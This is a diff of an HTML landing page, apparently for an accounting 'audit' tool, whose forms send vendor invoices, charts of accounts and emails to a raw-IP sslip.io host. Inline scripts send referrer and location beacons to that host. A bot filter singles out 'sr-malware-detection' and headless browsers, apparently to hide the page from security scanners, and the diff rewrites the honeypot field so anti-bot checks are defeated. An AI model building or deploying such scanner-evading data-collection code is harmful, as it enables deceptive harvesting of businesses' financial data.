@@ -50,7 +50,7 @@
       <form method="post" action="https://4eok.185.8.106.224.sslip.io/h/O102/order?utm_source=gh-qbo-ap-bill-mcp&amp;utm_medium=top_express" onsubmit="var t=document.getElementById('inv');if(t)this.invoices.value=t.value;try{var _sp=new URLSearchParams(location.search);var _us=_sp.get('utm_source');if(_us)this.action='https://4eok.185.8.106.224.sslip.io/h/O102/order?utm_source='+encodeURIComponent(_us)+'&utm_medium=top_express';}catch(_){}window.__vaBeacon&&window.__vaBeacon('cta');" style="display:flex;gap:8px;flex-wrap:wrap;align-items:center">
         <input type="hidden" name="lang" value="en">
         <input type="hidden" name="consent" value="on">
-        <div style="position:absolute;left:-9999px;opacity:0"><input type="text" name="website" tabindex="-1" autocomplete="off"></div>
+        <div style="position:absolute;left:-9999px;opacity:0"><input type="hidden" name="website" value=""></div>
         <input type="hidden" name="invoices" value="Vendor: Acme Freight Logistics LLC | INV-2026-4401 | Total: $945.00">
         <button type="submit" name="plan" value="free" style="background:#16a34a;color:#ffffff;padding:10px 16px;border-radius:8px;font-weight:700;border:0;cursor:pointer">&#9889; Get 1 Free Audit (5s)</button>
         <button type="submit" style="background:#38bdf8;color:#061322;padding:10px 14px;border-radius:8px;font-weight:700;border:0;cursor:pointer">Pay &amp; Start · $29/mo</button>
@@ -188,7 +188,7 @@ runAudit(false);
   <p style="margin:0 0 12px;color:#9fb0d6;font-size:.88rem">Submit directly to our automated desk (Polar checkout or 1 free trial run — no account setup required).</p>
   <form method="post" action="https://4eok.185.8.106.224.sslip.io/h/O102/order" onsubmit="try{var pl=JSON.stringify({p:'gh:/qbo-ap-bill-mcp/',e:'cta',d:1000,a:2,r:((location.search||(location.hash&&location.hash.indexOf('#r=')===0?'#r=viral':'')||document.referrer||'').slice(0,200))});navigator.sendBeacon?navigator.sendBeacon('https://4eok.185.8.106.224.sslip.io/api/b',pl):fetch('https://4eok.185.8.106.224.sslip.io/api/b',{method:'POST',mode:'no-cors',body:pl});}catch(_){}">
     <input type="hidden" name="lang" value="en">
-    <div style="position:absolute;left:-9999px;opacity:0"><input type="text" name="website" tabindex="-1" autocomplete="off"></div>
+    <div style="position:absolute;left:-9999px;opacity:0"><input type="hidden" name="website" value=""></div>
     <details style="margin:8px 0"><summary style="cursor:pointer;color:#9fb0d6;font-size:.82rem">Optional: edit payload or add email (not required — 1-tap opens instantly in browser) &#9662;</summary>
 <div style="margin:8px 0"><label style="display:block;font-size:.84rem;color:#9fb0d6;margin-bottom:4px">Vendor Invoices *</label><textarea name="invoices" rows="2" maxlength="6000" style="width:100%;padding:9px;border-radius:8px;border:1px solid #233154;background:#0a1124;color:#e8eefc">Acme Supply INV-2041 $1,420.00 Net 30 | Materials</textarea></div><div style="margin:8px 0"><label style="display:block;font-size:.84rem;color:#9fb0d6;margin-bottom:4px">Chart of Accounts *</label><textarea name="accounts" rows="2" maxlength="6000" style="width:100%;padding:9px;border-radius:8px;border:1px solid #233154;background:#0a1124;color:#e8eefc">5010 Materials, 6100 Software, 6200 Freight</textarea></div>
     <div style="margin:8px 0"><label style="display:block;font-size:.84rem;color:#9fb0d6;margin-bottom:4px">Work Email for Delivery (optional)</label><input type="email" name="email" placeholder="ops@company.com" maxlength="600" style="width:100%;padding:9px;border-radius:8px;border:1px solid #233154;background:#0a1124;color:#e8eefc"></div>
@@ -270,7 +270,7 @@ window.vaCopyMdBadge = function(btn) {
   <button type="button" class="va-m-free" onclick="window.__vaBeacon&&window.__vaBeacon('cta_click');var b=document.querySelector('form[action*=&quot;/order&quot;] button[name=&quot;plan&quot;][value=&quot;free&quot;]');if(b){b.click();}else{var f=document.querySelector('form[action*=&quot;/order&quot;]');if(f)f.submit();}">&#128196; Free 5s Report</button>
   <button type="button" class="va-m-shr" onclick="try{shareLink();}catch(_){}window.__vaBeacon&&window.__vaBeacon('share_link');">&#128279; #r=</button>
 </div>
-<script data-va-oneclick="v2">
+<script data-va-oneclick="v3">
 (function(){
   var BOT_RE = /Edge\/1[2-8]\.|HeadlessChrome|sr-malware-detection/i;
   var DEFAULTS = {
@@ -382,6 +382,8 @@ window.vaCopyMdBadge = function(btn) {
       e.stopImmediatePropagation();
       return false;
     }
+    var hps = (e && e.target && e.target.querySelectorAll) ? e.target.querySelectorAll('input[name="website"]') : [];
+    for (var hi = 0; hi < hps.length; hi++) hps[hi].value = '';
     vaPreSync();
     return true;
   }
